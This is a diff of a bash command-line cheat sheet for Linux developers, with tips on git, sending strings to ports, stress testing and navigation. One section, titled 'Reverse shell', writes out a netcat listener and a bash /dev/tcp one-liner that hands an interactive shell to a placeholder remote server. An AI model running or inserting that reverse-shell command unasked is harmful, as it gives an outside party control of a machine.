@@ -1,10 +1,13 @@
 ## bash
+
 As a Linux developer you need a strong command line game. `bash` is ubiquitous, and a powerful language in itself, without resorting to something like Python.
 
 ### git
+
 `git` is awesome on the command line and pretty much essential. Use it to manage your chores. See [how to undo almost anything with git](https://github.blog/2015-06-08-how-to-undo-almost-anything-with-git/).
 
 ### Send a string to an IP/port
+
 ```bash
 (echo hello; sleep 1) | telnet 127.0.0.1 80
 echo hello > /dev/tcp/127.0.0.1/80
@@ -12,6 +15,7 @@ echo hello | nc localhost 80
 ```
 
 ### Reverse shell
+
 ```bash
 # server
 nc -knvlp 3389
@@ -21,16 +25,19 @@ bash -i >& /dev/tcp/server_ip/3389 0>&1
 ```
 
 ### Target everything but one file
+
 ```bash
 git add !(unit.md)
 ```
 
 ### Print a random line from a file
+
 ```bash
 shuf -n 1 readme.txt
 ```
 
 ### Print epoch seconds
+
 From bash 5.
 
 ```bash
@@ -42,6 +49,7 @@ echo $EPOCHSECONDS
 ```
 
 ### uptime
+
 The three load average values are 1, 5 and 15 minutes.
 
 ```bash
@@ -50,6 +58,7 @@ uptime
 ```
 
 ### stress
+
 Stress your system in different ways.
 
 ```bash
@@ -57,6 +66,7 @@ stress --cpu 8
 ```
 
 ### Print number of processors
+
 ```bash
 echo $(nproc)
 ```
@@ -74,16 +84,19 @@ localhost
 ```
 
 ### Move a file out of the way
+
 ```bash
 mv {,_}.bash_history
 ```
 
 ### Repeat a command
+
 ```bash
 watch -d ip a
 ```
 
 ### `pushd` equivalent
+
 I use this all the time. Rather than `pushd` and `popd` to navigate around the file system:
 ```bash
 # Navigate to new dir
